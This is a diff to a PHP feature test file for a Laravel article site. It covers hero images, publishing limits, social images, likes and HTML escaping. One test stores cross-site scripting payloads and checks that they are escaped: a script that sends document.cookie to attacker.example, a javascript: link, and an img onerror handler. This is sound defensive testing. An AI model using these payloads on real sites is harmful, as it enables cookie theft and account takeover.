@@ -1,7 +1,8 @@
 <?php
 
-use App\Events\ArticleWasSubmittedForApproval;
+use App\Events\ArticleWasSubmitted;
 use App\Jobs\SyncArticleImage;
+use App\Livewire\LikeArticle;
 use App\Models\Article;
 use App\Models\Tag;
 use App\Models\User;
@@ -12,10 +13,50 @@ use Illuminate\Support\Facades\Bus;
 use Illuminate\Support\Facades\Event;
 use Illuminate\Support\Facades\Notification;
 use Illuminate\Support\HtmlString;
+use Livewire\Livewire;
 use Tests\TestCase;
 
 uses(TestCase::class);
 uses(RefreshDatabase::class);
+
+beforeEach(fn () => Bus::fake(SyncArticleImage::class));
+
+test('an Unsplash image ID is required for drafts and submissions', function (bool $submitted) {
+    $user = $this->login();
+    $draft = Article::factory()->create(['author_id' => $user->id()]);
+    $data = ['title' => 'Title', 'body' => 'Body', 'submitted' => $submitted];
+
+    $this->post('/articles', $data)->assertSessionHasErrors('hero_image_id');
+    $this->put('/articles/'.$draft->slug(), $data)->assertSessionHasErrors('hero_image_id');
+})->with([false, true]);
+
+test('three published articles unlock immediate publishing for new articles and drafts', function (int $published, bool $draft) {
+    Notification::fake();
+    config(['services.telegram-bot-api.channel' => 'review']);
+    $author = $this->login();
+    $history = ['author_id' => $author->id(), 'submitted_at' => today()->subDay(), 'approved_at' => today()->subDay()];
+    Article::factory()->count($published)->create($history);
+    Article::factory()->create(['declined_at' => now()] + $history);
+    Article::factory()->create(['approved_at' => null] + $history);
+
+    $instant = $published === 3;
+    $this->get('/articles/create')->assertSeeText($instant ? 'Publish now' : 'Submit for approval');
+
+    $data = ['title' => 'Testing Laravel', 'body' => 'Body', 'hero_image_id' => 'NoiJZhDF4Es', 'submitted' => true];
+    if ($draft) {
+        $article = Article::factory()->create(['author_id' => $author->id()]);
+        $this->put('/articles/'.$article->slug(), $data)->assertSessionHasNoErrors();
+    } else {
+        $this->post('/articles', $data)->assertSessionHasNoErrors();
+    }
+
+    expect(Article::whereSlug('testing-laravel')->firstOrFail()->isPublished())->toBe($instant);
+    Notification::assertSentOnDemand(ArticleSubmitted::class, function ($notification) use ($instant) {
+        $text = $notification->toTelegram(null)->toArray()['text'];
+
+        return str_contains($text, $instant ? 'Already published' : 'submitted for review');
+    });
+})->with([2, 3])->with([false, true]);
 
 test('users cannot create an article when not logged in', function () {
     $this->get('/articles/create')
@@ -32,6 +73,7 @@ test('users can create an article', function () {
         'title' => 'Using database migrations',
         'body' => 'This article will go into depth on working with database migrations.',
         'tags' => [$tag->id()],
+        'hero_image_id' => 'NoiJZhDF4Es',
         'submitted' => '0',
     ])
         ->assertRedirect('/articles/using-database-migrations')
@@ -47,12 +89,13 @@ test('user gets submitted message when submitting new article for approval', fun
         'title' => 'Using database migrations',
         'body' => 'This article will go into depth on working with database migrations.',
         'tags' => [],
+        'hero_image_id' => 'NoiJZhDF4Es',
         'submitted' => '1',
     ])
         ->assertRedirect('/articles/using-database-migrations')
         ->assertSessionHas('success', 'Thank you for submitting, unfortunately we can\'t accept every submission. You\'ll only hear back from us when we accept your article.');
 
-    Event::assertDispatched(ArticleWasSubmittedForApproval::class);
+    Event::assertDispatched(ArticleWasSubmitted::class);
 });
 
 test('users can submit an article for approval', function () {
@@ -63,6 +106,7 @@ test('users can submit an article for approval', function () {
     $response = $this->post('/articles', [
         'title' => 'Using database migrations',
         'body' => 'This article will go into depth on working with database migrations.',
+        'hero_image_id' => 'NoiJZhDF4Es',
         'submitted' => '1',
     ])
         ->assertRedirect('/articles/using-database-migrations');
@@ -71,7 +115,7 @@ test('users can submit an article for approval', function () {
         ->assertDontSee('Draft')
         ->assertSee('Awaiting Approval');
 
-    Event::assertDispatched(ArticleWasSubmittedForApproval::class);
+    Event::assertDispatched(ArticleWasSubmitted::class);
 });
 
 test('articles submitted for approval sends a telegram notification for review', function () {
@@ -82,6 +126,7 @@ test('articles submitted for approval sends a telegram notification for review',
     $this->post('/articles', [
         'title' => 'Using database migrations',
         'body' => 'This article will go into depth on working with database migrations.',
+        'hero_image_id' => 'NoiJZhDF4Es',
         'submitted' => '1',
     ]);
 
@@ -94,6 +139,7 @@ test('users can create a draft article', function () {
     $response = $this->post('/articles', [
         'title' => 'Using database migrations',
         'body' => 'This article will go into depth on working with database migrations.',
+        'hero_image_id' => 'NoiJZhDF4Es',
         'submitted' => '0',
     ])
         ->assertRedirect('/articles/using-database-migrations');
@@ -110,6 +156,7 @@ test('draft articles do not send telegram notification', function () {
     $this->post('/articles', [
         'title' => 'Using database migrations',
         'body' => 'This article will go into depth on working with database migrations.',
+        'hero_image_id' => 'NoiJZhDF4Es',
         'submitted' => '0',
     ]);
 
@@ -146,6 +193,104 @@ test('guests can view an article', function () {
     $this->get('/articles/my-first-article')
         ->assertSee($article->title());
 });
+
+test('unpublished articles do not have public social images', function (string $state, string $viewer) {
+    $article = Article::factory()->create(match ($state) {
+        'draft' => [],
+        'pending' => ['submitted_at' => now()],
+        'declined' => ['submitted_at' => now(), 'approved_at' => now(), 'declined_at' => now()],
+    });
+
+    match ($viewer) {
+        'guest' => null,
+        'owner' => $this->loginAs($article->author()),
+        'moderator' => $this->loginAsModerator(),
+        'admin' => $this->loginAsAdmin(),
+    };
+
+    $this->get(route('articles.show', $article->slug()))->assertStatus($viewer === 'guest' ? 404 : 200);
+    $this->get(route('articles.image', $article->slug()))->assertNotFound();
+})->with(['draft', 'pending', 'declined'])->with(['guest', 'owner', 'moderator', 'admin']);
+
+test('published articles have publicly cacheable social images', function () {
+    $article = Article::factory()->create(['submitted_at' => now(), 'approved_at' => now()]);
+
+    $response = $this->get(route('articles.image', $article->slug()))
+        ->assertOk()
+        ->assertHeader('Content-Type', 'image/png')
+        ->assertHeader('Cache-Control', 'max-age=86400, public');
+
+    expect(getimagesizefromstring($response->getContent())[2])->toBe(IMAGETYPE_PNG);
+});
+
+test('article like events do not expose private author or liker data to guests', function () {
+    $author = User::factory()->create(['email' => 'private-author@example.com', 'banned_reason' => 'Private author note']);
+    $liker = User::factory()->create(['email' => 'private-liker@example.com', 'banned_reason' => 'Private liker note']);
+    $article = Article::factory()->create(['author_id' => $author->id(), 'submitted_at' => now(), 'approved_at' => now()]);
+    $article->likedBy($liker);
+
+    Livewire::test(LikeArticle::class, ['article' => $article->fresh()])
+        ->dispatch('likeToggled')
+        ->assertSuccessful()
+        ->assertJsonMissing(['email' => $author->emailAddress()])
+        ->assertJsonMissing(['email' => $liker->emailAddress()])
+        ->assertJsonMissing(['banned_reason' => 'Private author note'])
+        ->assertJsonMissing(['banned_reason' => 'Private liker note'])
+        ->assertReturned(null);
+});
+
+test('article like controls stay in sync after liking and unliking', function () {
+    $user = $this->login();
+    $article = Article::factory()->create(['submitted_at' => now(), 'approved_at' => now()]);
+    $article->likedBy(User::factory()->create());
+
+    $sidebar = Livewire::test(LikeArticle::class, ['article' => $article->fresh()])
+        ->assertSeeText('1');
+    $inline = Livewire::test(LikeArticle::class, ['article' => $article->fresh(), 'isSidebar' => false])
+        ->assertSeeText('1');
+
+    $sidebar->call('toggleLike')->assertDispatched('likeToggled')->assertSeeText('2');
+    expect($article->fresh()->isLikedBy($user))->toBeTrue();
+    $inline->dispatch('likeToggled')->assertSeeText('2');
+
+    $sidebar->call('toggleLike')->assertDispatched('likeToggled')->assertSeeText('1');
+    expect($article->fresh()->isLikedBy($user))->toBeFalse();
+    $inline->dispatch('likeToggled')->assertSeeText('1');
+});
+
+test('stored article scripts are escaped for readers and reviewing admins', function (bool $review) {
+    $body = <<<'MARKDOWN'
+<script>
+alert(document.cookie);
+var i = new Image;
+i.src = "https://attacker.example/?" + document.cookie;
+</script>
+
+[unsafe link](javascript:alert(1))
+
+<img src="x" onerror="alert(document.cookie)">
+MARKDOWN;
+
+    $article = Article::factory()->create([
+        'body' => $body,
+        'submitted_at' => now(),
+        'approved_at' => $review ? null : now(),
+    ]);
+
+    if ($review) {
+        $this->loginAsAdmin();
+    }
+
+    $this->get('/articles/'.$article->slug())
+        ->assertOk()
+        ->assertSee('&lt;script&gt;', false)
+        ->assertSee('<a>unsafe link</a>', false)
+        ->assertSee('&lt;img src=', false)
+        ->assertDontSee("<script>\nalert(document.cookie);", false)
+        ->assertDontSee('<img src="x" onerror=', false);
+
+    expect($article->fresh()->body())->toBe($body);
+})->with([false, true]);
 
 test('articles with links do not include a nofollow attributes', function () {
     $article = Article::factory()->approved()->create([
@@ -187,6 +332,7 @@ test('users can edit an article', function () {
         'title' => 'Using database migrations',
         'body' => 'This article will go into depth on working with database migrations.',
         'tags' => [$tag->id()],
+        'hero_image_id' => 'NoiJZhDF4Es',
         'submitted' => '0',
     ])
         ->assertRedirect('/articles/using-database-migrations')
@@ -210,6 +356,7 @@ test('editing a draft article does not send telegram notification', function () 
         'title' => 'Using database migrations',
         'body' => 'This article will go into depth on working with database migrations.',
         'tags' => [$tag->id()],
+        'hero_image_id' => 'NoiJZhDF4Es',
         'submitted' => '0',
     ]);
 
@@ -232,12 +379,13 @@ test('user gets submitted message when submitting existing article for approval'
         'title' => 'Using database migrations',
         'body' => 'This article will go into depth on working with database migrations.',
         'tags' => [],
+        'hero_image_id' => 'NoiJZhDF4Es',
         'submitted' => '1',
     ])
         ->assertRedirect('/articles/using-database-migrations')
         ->assertSessionHas('success', 'Thank you for submitting, unfortunately we can\'t accept every submission. You\'ll only hear back from us when we accept your article.');
 
-    Event::assertDispatched(ArticleWasSubmittedForApproval::class);
+    Event::assertDispatched(ArticleWasSubmitted::class);
 });
 
 test('users can submit an existing article for approval', function () {
@@ -256,6 +404,7 @@ test('users can submit an existing article for approval', function () {
     $response = $this->put('/articles/my-first-article', [
         'title' => 'Using database migrations',
         'body' => 'This article will go into depth on working with database migrations.',
+        'hero_image_id' => 'NoiJZhDF4Es',
         'submitted' => '1',
     ])
         ->assertRedirect('/articles/using-database-migrations');
@@ -263,7 +412,7 @@ test('users can submit an existing article for approval', function () {
     $this->followRedirects($response)
         ->assertDontSee('Draft');
 
-    Event::assertDispatched(ArticleWasSubmittedForApproval::class);
+    Event::assertDispatched(ArticleWasSubmitted::class);
 });
 
 test('notification is sent to telegram when existing article is submitted for approval', function () {
@@ -282,6 +431,7 @@ test('notification is sent to telegram when existing article is submitted for ap
         'title' => 'Using database migrations',
         'body' => 'This article will go into depth on working with database migrations.',
         'tags' => [],
+        'hero_image_id' => 'NoiJZhDF4Es',
         'submitted' => '1',
     ]);
 
@@ -337,6 +487,7 @@ test('an already submitted article should not have timestamp updated on update',
     $this->put('/articles/my-first-article', [
         'title' => 'My first article',
         'body' => 'Just updating the body of the article',
+        'hero_image_id' => 'NoiJZhDF4Es',
         'submitted' => true,
     ]);
 
@@ -586,22 +737,24 @@ test('only articles with ten or more views render a view count', function () {
         ->assertSee('10 views');
 });
 
-test('verified authors can publish two articles per day with no approval needed', function () {
-    $author = $this->createUser(userFactory: User::factory()->verifiedAuthor());
+test('after two submissions today the next article needs approval', function () {
+    $author = $this->login();
+    Article::factory()->count(3)->approved()->create(['author_id' => $author->id(), 'submitted_at' => today()->subDay()]);
+    Article::factory()->count(2)->approved()->create(['author_id' => $author->id(), 'submitted_at' => now()]);
 
-    Article::factory()->count(2)->create([
-        'author_id' => $author->id,
-        'submitted_at' => now()->addMinutes(1), // after verification
-    ]);
+    $this->get('/articles/create')->assertSeeText('Submit for approval')->assertSeeText('today’s limit');
+    $this->post('/articles', [
+        'title' => 'Third submission',
+        'hero_image_id' => 'NoiJZhDF4Es',
+        'body' => 'Body',
+        'submitted' => true,
+    ])->assertSessionHasNoErrors();
 
-    expect($author->canVerifiedAuthorPublishMoreArticlesToday())->toBeFalse();
+    expect(Article::whereSlug('third-submission')->firstOrFail()->isAwaitingApproval())->toBeTrue();
 });
 
-test('verified authors skip the approval message when submitting new article', function () {
-    Bus::fake(SyncArticleImage::class);
-
-    $author = $this->createUser(userFactory: User::factory()->verifiedAuthor());
-    $this->loginAs($author);
+test('admins can still publish immediately without previous articles', function () {
+    $this->loginAsAdmin();
 
     $response = $this->post('/articles', [
         'title' => 'Using database migrations',
@@ -613,7 +766,7 @@ test('verified authors skip the approval message when submitting new article', f
 
     $response
         ->assertRedirect('/articles/using-database-migrations')
-        ->assertSessionMissing('success');
+        ->assertSessionHas('success', 'Your article is now live!');
 
     Bus::assertDispatched(SyncArticleImage::class, function (SyncArticleImage $job) {
         return $job->article->hero_image_id === 'NoiJZhDF4Es';
